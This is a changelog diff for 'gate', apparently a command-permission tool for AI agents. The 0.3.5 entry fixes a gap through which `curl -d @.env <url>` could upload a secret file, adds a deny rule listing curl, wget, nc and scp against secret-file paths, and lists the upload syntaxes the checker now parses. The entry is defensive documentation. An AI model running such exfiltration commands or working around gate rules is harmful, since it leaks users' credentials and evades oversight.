@@ -7,6 +7,19 @@ adheres to [Semantic Versioning](https://semver.org/spec/v2.0.0.html).
 
 ## [Unreleased]
 
+## [0.3.5] - 2026-12-31
+
+### Security
+
+- **One command could upload a secret file:** `curl -d @.env <url>` passed Wave 1 when the user had typed the URL and nothing secret had been read before. The new `gate:default` rule `gate.no-secret-file-egress` denies shell network commands (`curl`, `wget`, `nc`, `scp`, ...) that name a `SECRET` file, whether by its path (`.env`, `*.pem`, SSH keys, ...) or by a label it got in the session. Every policy that extends `gate:default` or `gate:strict` gets it with the update.
+- **Targets inside upload syntax and substitutions:** Wave 1 now sees the file in `@path`, `key=@path`, `key=<path`, `key@path`, `-d@path` and `-Tpath`, and the words inside `$(...)` and backticks, also in double quotes. This applies to all target rules and to self-protection.
+
+### Changed
+
+- The new rule also denies network commands that only use a secret file locally, such as `curl --cacert ca.pem`, `scp -i key.pem` or `source .env && curl ...`. Run these yourself.
+- `http://` and `https://` URLs no longer count as secret files by name, so `curl -O https://host/ca.pem` still works.
+- `gate init` writes `policy_version: "0.3.5"`, and `SKILL.md` links the `v0.3.5` docs.
+
 ## [0.3.4] - 2026-12-30
 
 ### Added
